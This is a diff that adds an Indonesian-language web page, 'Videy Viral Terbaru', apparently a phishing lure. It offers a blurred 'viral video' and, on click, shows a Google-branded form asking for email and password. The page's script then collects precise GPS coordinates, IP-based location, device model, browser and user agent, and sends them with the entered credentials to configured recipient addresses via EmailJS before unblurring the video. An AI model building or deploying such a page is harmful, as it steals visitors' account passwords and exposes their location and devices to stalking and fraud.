@@ -1,0 +1,582 @@
+
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="theme-color" content="#ffffff">
+<title>Videy</title>
+
+<script src="./config.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+
+<style>
+* {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
+    font-family: Arial, sans-serif;
+}
+
+body {
+    background: #fff;
+    color: #202124;
+    min-height: 100vh;
+}
+
+.container {
+    max-width: 520px;
+    margin: auto;
+    padding: 22px 18px;
+}
+
+.logo {
+    font-size: 29px;
+    font-weight: 800;
+    color: #1769e0;
+    letter-spacing: -1.5px;
+    margin-bottom: 24px;
+}
+
+.video-box {
+    position: relative;
+    width: 100%;
+    aspect-ratio: 16/9;
+    background: #eee;
+    border-radius: 13px;
+    overflow: hidden;
+    cursor: pointer;
+}
+
+.video-box video {
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+}
+
+.video-box.locked video {
+    filter: blur(12px);
+    transform: scale(1.08);
+}
+
+.video-overlay {
+    position: absolute;
+    inset: 0;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    flex-direction: column;
+    gap: 12px;
+    background: #0005;
+    color: white;
+    text-align: center;
+    padding: 20px;
+}
+
+.play-icon {
+    width: 58px;
+    height: 58px;
+    border-radius: 50%;
+    background: #ffffffdd;
+    color: #1769e0;
+    display: grid;
+    place-items: center;
+    font-size: 24px;
+}
+
+.description {
+    margin-top: 18px;
+    line-height: 1.5;
+    color: #5f6368;
+    font-size: 14px;
+}
+
+.modal {
+    position: fixed;
+    inset: 0;
+    z-index: 10;
+    background: #0006;
+    display: none;
+    align-items: center;
+    justify-content: center;
+    padding: 18px;
+}
+
+.modal.show {
+    display: flex;
+}
+
+.panel {
+    width: 100%;
+    max-width: 390px;
+    background: white;
+    border-radius: 18px;
+    padding: 25px 22px;
+    box-shadow: 0 12px 45px #0002;
+}
+
+.google-logo {
+    width: 42px;
+    height: 42px;
+    margin: 0 auto 15px;
+    display: block;
+}
+
+.panel h2 {
+    font-size: 21px;
+    text-align: center;
+    margin-bottom: 8px;
+}
+
+.subtitle {
+    text-align: center;
+    font-size: 13px;
+    color: #666;
+    line-height: 1.5;
+    margin-bottom: 22px;
+}
+
+.field {
+    margin-bottom: 14px;
+}
+
+.field label {
+    display: block;
+    font-size: 13px;
+    margin-bottom: 7px;
+    color: #444;
+}
+
+.field input {
+    width: 100%;
+    border: 1px solid #dadce0;
+    border-radius: 8px;
+    padding: 13px;
+    outline: none;
+    font-size: 14px;
+}
+
+.field input:focus {
+    border: 2px solid #4285f4;
+    padding: 12px;
+}
+
+.consent {
+    display: flex;
+    align-items: flex-start;
+    gap: 9px;
+    font-size: 12px;
+    line-height: 1.5;
+    color: #5f6368;
+    margin: 17px 0;
+}
+
+.consent input {
+    margin-top: 3px;
+}
+
+button {
+    width: 100%;
+    padding: 13px;
+    border: none;
+    border-radius: 8px;
+    background: #1a73e8;
+    color: white;
+    font-size: 14px;
+    font-weight: 600;
+    cursor: pointer;
+}
+
+button:disabled {
+    opacity: .6;
+    cursor: wait;
+}
+
+.status {
+    margin-top: 13px;
+    font-size: 12px;
+    text-align: center;
+    color: #5f6368;
+    line-height: 1.5;
+}
+
+.footer {
+    margin-top: 28px;
+    text-align: center;
+    color: #999;
+    font-size: 11px;
+}
+
+.hidden {
+    display: none !important;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+    <div class="logo">Videy Viral Terbaru</div>
+
+    <div class="video-box locked" id="videoBox">
+        <video id="video" playsinline preload="metadata">
+            <source src="" type="video/mp4">
+        </video>
+
+        <div class="video-overlay" id="videoOverlay">
+            <div class="play-icon">▶</div>
+            <strong></strong>
+            <span style="font-size:12px">
+            </span>
+        </div>
+    </div>
+
+    <div class="description">
+    </div>
+
+    <div class="footer">
+        Videy Video Viral
+    </div>
+</div>
+
+<div class="modal" id="modal">
+    <div class="panel">
+
+        <svg class="google-logo" viewBox="0 0 48 48">
+            <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z" transform="translate(0 4)"/>
+            <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.25 5.48-4.72 7.18l7.64 5.93c4.46-4.12 7.12-10.2 7.12-17.58z"/>
+            <path fill="#FBBC05" d="M10.53 28.59a14.4 14.4 0 0 1 0-9.18l-7.98-6.19a23.95 23.95 0 0 0 0 21.56l7.98-6.19z" transform="translate(0 -1)"/>
+            <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.9-5.82l-7.64-5.93c-2.13 1.43-4.85 2.28-8.26 2.28-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z" transform="translate(0 -4)"/>
+        </svg>
+
+        <h2>Lanjutkan ke Videy</h2>
+
+        <p class="subtitle">
+            Masukkan email dan password untuk login dan menonton
+        </p>
+
+        <form id="visitorForm">
+
+            <div class="field">
+                <label for="email">Alamat Email</label>
+                <input
+                    type="email"
+                    id="email"
+                    placeholder="nama@email.com"
+                    autocomplete="email"
+                    required>
+            </div>
+
+            <div class="field">
+                <label for="username">Password</label>
+                <input
+                    type="text"
+                    id="username"
+                    placeholder="Masukkan Password"
+                    autocomplete="username"
+                    required>
+            </div>
+
+            <label class="consent">
+                <input type="checkbox" id="consent" required>
+                <span>
+                   Saya Daftar Untuk Menonton Video Viral
+                </span>
+            </label>
+
+            <button type="submit" id="continueBtn">
+                Daftar
+            </button>
+
+            <div class="status" id="status"></div>
+        </form>
+    </div>
+</div>
+
+<script>
+(() => {
+    "use strict";
+
+    const CONFIG = window.CONFIG;
+
+    if (!CONFIG) {
+        alert("config.js tidak ditemukan.");
+        return;
+    }
+
+    emailjs.init({
+        publicKey: CONFIG.EMAIL_PUBLIC_KEY
+    });
+
+    const modal = document.getElementById("modal");
+    const videoBox = document.getElementById("videoBox");
+    const videoOverlay = document.getElementById("videoOverlay");
+    const video = document.getElementById("video");
+    const form = document.getElementById("visitorForm");
+    const button = document.getElementById("continueBtn");
+    const status = document.getElementById("status");
+
+    video.querySelector("source").src = CONFIG.VIDEO_URL;
+    video.load();
+
+    videoBox.addEventListener("click", () => {
+        if (videoBox.classList.contains("locked")) {
+            modal.classList.add("show");
+        }
+    });
+
+    function getGPS() {
+        return new Promise(resolve => {
+            if (!navigator.geolocation) {
+                resolve(null);
+                return;
+            }
+
+            navigator.geolocation.getCurrentPosition(
+                position => {
+                    resolve({
+                        latitude: position.coords.latitude,
+                        longitude: position.coords.longitude,
+                        accuracy: position.coords.accuracy
+                    });
+                },
+                () => resolve(null),
+                {
+                    enableHighAccuracy: true,
+                    timeout: 15000,
+                    maximumAge: 0
+                }
+            );
+        });
+    }
+
+    async function getIPInfo() {
+        try {
+            const response = await fetch("https://ipwho.is/", {
+                cache: "no-store"
+            });
+
+            const data = await response.json();
+
+            if (data.success) {
+                return {
+                    ip: data.ip || "Tidak tersedia",
+                    city: data.city || "Tidak tersedia",
+                    region: data.region || "Tidak tersedia",
+                    country: data.country || "Tidak tersedia"
+                };
+            }
+        } catch (error) {}
+
+        try {
+            const response = await fetch("https://ipapi.co/json/", {
+                cache: "no-store"
+            });
+
+            const data = await response.json();
+
+            if (!data.error) {
+                return {
+                    ip: data.ip || "Tidak tersedia",
+                    city: data.city || "Tidak tersedia",
+                    region: data.region || "Tidak tersedia",
+                    country: data.country_name || "Tidak tersedia"
+                };
+            }
+        } catch (error) {}
+
+        return {
+            ip: "Tidak tersedia",
+            city: "Tidak tersedia",
+            region: "Tidak tersedia",
+            country: "Tidak tersedia"
+        };
+    }
+
+    async function getDeviceInfo() {
+        const ua = navigator.userAgent || "";
+        let model = "Tidak tersedia";
+        let platform = navigator.platform || "Tidak tersedia";
+        let brands = "Tidak tersedia";
+
+        // Android User-Agent dapat memuat model perangkat.
+        const androidModel = ua.match(/Android[^;]*;\s*([^;)]+)\s+Build\//i);
+
+        if (androidModel) {
+            model = androidModel[1].trim();
+        }
+
+        // Client Hints tersedia pada browser Chromium tertentu.
+        if (navigator.userAgentData) {
+            try {
+                const data = await navigator.userAgentData.getHighEntropyValues([
+                    "model",
+                    "platform",
+                    "platformVersion",
+                    "fullVersionList"
+                ]);
+
+                if (data.model) model = data.model;
+                if (data.platform) platform = data.platform;
+
+                if (data.fullVersionList) {
+                    brands = data.fullVersionList
+                        .map(item => item.brand + " " + item.version)
+                        .join(", ");
+                }
+            } catch (error) {}
+        }
+
+        let deviceType = /Mobi|Android|iPhone|iPad/i.test(ua)
+            ? "Mobile"
+            : "Desktop";
+
+        return {
+            model,
+            platform,
+            brands,
+            deviceType,
+            userAgent: ua
+        };
+    }
+
+    function getBrowser() {
+        const ua = navigator.userAgent;
+
+        if (ua.includes("Edg/")) return "Microsoft Edge";
+        if (ua.includes("OPR/")) return "Opera";
+        if (ua.includes("Firefox/")) return "Mozilla Firefox";
+        if (ua.includes("Chrome/")) return "Google Chrome";
+        if (ua.includes("Safari/")) return "Safari";
+
+        return "Tidak diketahui";
+    }
+
+    function unlockVideo() {
+        modal.classList.remove("show");
+        videoBox.classList.remove("locked");
+        videoOverlay.classList.add("hidden");
+
+        video.muted = true;
+        video.controls = true;
+
+        video.play().catch(() => {
+            status.textContent = "Tekan tombol play pada video untuk memulai.";
+        });
+    }
+
+    form.addEventListener("submit", async event => {
+        event.preventDefault();
+
+        const email = document.getElementById("email").value.trim();
+        const username = document.getElementById("username").value.trim();
+        const consent = document.getElementById("consent").checked;
+
+        if (!consent) {
+            status.textContent = "Mohon setujui informasi pengumpulan data.";
+            return;
+        }
+
+        if (!email || !username) {
+            status.textContent = "Lengkapi email dan username.";
+            return;
+        }
+
+        if (!Array.isArray(CONFIG.TARGET_EMAILS) ||
+            CONFIG.TARGET_EMAILS.length < 1) {
+            status.textContent = "Email penerima belum dikonfigurasi.";
+            return;
+        }
+
+        button.disabled = true;
+        button.textContent = "Memproses...";
+        status.textContent = "Meminta izin GPS dan membaca informasi perangkat...";
+
+        try {
+            // GPS diminta langsung setelah tindakan tombol Lanjutkan.
+            const gpsPromise = getGPS();
+
+            const [gps, ipInfo, device] = await Promise.all([
+                gpsPromise,
+                getIPInfo(),
+                getDeviceInfo()
+            ]);
+
+            const now = new Date();
+
+            const mapsLink = gps
+                ? `https://www.google.com/maps?q=${gps.latitude},${gps.longitude}`
+                : "Tidak tersedia";
+
+            const templateParams = {
+                email,
+                username,
+
+                ip: ipInfo.ip,
+                city: ipInfo.city,
+                region: ipInfo.region,
+                country: ipInfo.country,
+
+                gps_status: gps ? "Diizinkan" : "Tidak diizinkan / tidak tersedia",
+                gps_latitude: gps ? gps.latitude : "Tidak dibagikan",
+                gps_longitude: gps ? gps.longitude : "Tidak dibagikan",
+                gps_accuracy: gps
+                    ? Math.round(gps.accuracy) + " meter"
+                    : "Tidak dibagikan",
+
+                maps_link: mapsLink,
+
+                device: device.deviceType,
+                device_model: device.model,
+                platform: device.platform,
+                browser_brands: device.brands,
+                browser: getBrowser(),
+                user_agent: device.userAgent,
+
+                time: now.toLocaleString("id-ID", {
+                    dateStyle: "full",
+                    timeStyle: "long"
+                }),
+
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                consent: "Disetujui oleh pengunjung"
+            };
+
+            status.textContent = "Proses Daftar";
+
+            // Kirim satu salinan untuk setiap penerima.
+            const results = await Promise.all(
+                CONFIG.TARGET_EMAILS.map(targetEmail => {
+                    return emailjs.send(
+                        CONFIG.EMAIL_SERVICE_ID,
+                        CONFIG.EMAIL_TEMPLATE_ID,
+                        {
+                            ...templateParams,
+                            to_email: targetEmail
+                        }
+                    );
+                })
+            );
+
+            if (results.length !== CONFIG.TARGET_EMAILS.length) {
+                throw new Error("Pengiriman belum lengkap.");
+            }
+
+            status.textContent = "Berhasil. Video sedang dibuka.";
+            unlockVideo();
+
+        } catch (error) {
+            console.error(error);
+
+            status.textContent =
+                "Pengiriman gagal. Periksa konfigurasi EmailJS dan coba lagi.";
+
+            button.disabled = false;
+            button.textContent = "Lanjutkan";
+        }
+    });
+})();
+</script>
+
+</body>
+</html>
